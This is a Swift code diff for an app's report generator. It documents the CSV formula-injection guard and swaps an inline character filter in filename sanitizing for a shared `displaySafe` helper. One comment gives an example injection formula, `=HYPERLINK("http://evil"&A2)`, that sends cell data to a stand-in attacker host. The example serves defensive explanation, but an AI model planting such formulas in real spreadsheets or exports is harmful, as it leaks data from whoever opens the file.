@@ -150,6 +150,12 @@ enum ReportGenerator {
     /// named e.g. `=HYPERLINK("http://evil"&A2)` would run when the analyst opens
     /// the report. Prefixing with a single quote makes the spreadsheet treat the
     /// cell as literal text. Mirrors Android's ReportBuilder.q().
+    ///
+    /// Formula injection is all this handles. The OTHER way a cell lies to the
+    /// analyst — bidi overrides and zero-width characters making a value render as
+    /// something it is not — is neutralized upstream by `.displaySafe` at the
+    /// decode boundary, so it is already gone by the time a value gets here. Do not
+    /// re-add character filtering to this function; keep the two concerns separate.
     private static func csvCell(_ value: String) -> String {
         let triggers: Set<Character> = ["=", "+", "-", "@", "\t", "\r"]
         let guarded = (value.first.map { triggers.contains($0) } ?? false) ? "'" + value : value
@@ -158,11 +164,12 @@ enum ReportGenerator {
 
     private static func sanitize(_ name: String) -> String {
         // Strip control characters + filesystem-unsafe chars (parity with Android
-        // ReportBuilder.fileStem hardening).
+        // ReportBuilder.fileStem hardening). The character-level pass is
+        // `String.displaySafe` (Shared/DisplaySafeText.swift) — this method used to
+        // carry its own copy of that filter, and it was the only place in the app
+        // that had one, which is how the bidi gap survived everywhere else.
         let cleaned = name
-            .unicodeScalars
-            .filter { !$0.properties.isDefaultIgnorableCodePoint && CharacterSet.controlCharacters.inverted.contains($0) }
-            .reduce(into: "") { $0.unicodeScalars.append($1) }
+            .displaySafe
             .replacingOccurrences(of: "/", with: "-")
             .replacingOccurrences(of: "\\", with: "-")
             .replacingOccurrences(of: " ", with: "-")
